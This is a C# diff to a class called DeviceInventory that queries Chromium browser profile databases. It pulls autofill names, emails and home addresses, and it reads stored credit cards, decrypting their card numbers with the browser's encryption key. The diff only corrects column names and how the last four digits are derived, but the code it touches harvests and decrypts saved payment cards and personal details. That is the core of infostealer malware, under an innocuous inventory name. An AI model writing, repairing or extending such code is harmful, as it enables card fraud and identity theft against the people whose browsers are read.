@@ -928,7 +928,7 @@ internal static class DeviceInventory
             "UNION ALL SELECT 'NAME_FIRST',first_name,0,0 FROM autofill_profile_names WHERE first_name<>'' " +
             "UNION ALL SELECT 'NAME_MIDDLE',middle_name,0,0 FROM autofill_profile_names WHERE middle_name<>'' " +
             "UNION ALL SELECT 'NAME_LAST',last_name,0,0 FROM autofill_profile_names WHERE last_name<>'' " +
-            "UNION ALL SELECT 'EMAIL_ADDRESS',email_address,0,0 FROM autofill_profile_emails WHERE email_address<>'' " +
+            "UNION ALL SELECT 'EMAIL_ADDRESS',email,0,0 FROM autofill_profile_emails WHERE email<>'' " +
             "UNION ALL SELECT 'COMPANY_NAME',company_name,0,0 FROM autofill_profiles WHERE company_name<>'' " +
             "UNION ALL SELECT 'ADDRESS_HOME_LINE1',street_address,0,0 FROM autofill_profiles WHERE street_address<>'' " +
             "UNION ALL SELECT 'ADDRESS_HOME_CITY',city,0,0 FROM autofill_profiles WHERE city<>'' " +
@@ -979,8 +979,8 @@ internal static class DeviceInventory
         string profilePath, BrowserRoot root, BrowserProfileCard profile, List<string> warnings)
     {
         var database = Path.Combine(profilePath, "Web Data");
-        const string sql = "SELECT name_on_card, COALESCE(nickname,''), expiration_month, " +
-            "CAST(expiration_year AS TEXT), hex(card_number_encrypted), COALESCE(last_four,'') FROM credit_cards LIMIT 1000";
+        const string sql = "SELECT name_on_card, COALESCE(origin,''), expiration_month, " +
+            "CAST(expiration_year AS TEXT), hex(card_number_encrypted) FROM credit_cards LIMIT 1000";
         var rows = QuerySqlite(database, sql, out var opened);
         if (!opened) return [];
         var key = ReadChromiumEncryptionKey(profilePath, root);
@@ -996,7 +996,9 @@ internal static class DeviceInventory
                 "https://payments.invalid/", "Payments · " + profile.Browser + " · " + profile.Profile,
                 profile.Browser, profile.Profile, "payment", 0,
                 "", "", "", "expiry", "",
-                "", "", "", row.Text1, row.Text5, row.Number.ToString(), row.Text3, cardNumber));
+                "", "", "", row.Text1,
+                cardNumber.Length >= 4 ? cardNumber[^4..] : "",
+                row.Number.ToString(), row.Text3, cardNumber));
         }
         if (locked > 0)
             warnings.Add(profile.Browser + " · " + profile.Profile + ": " + locked +
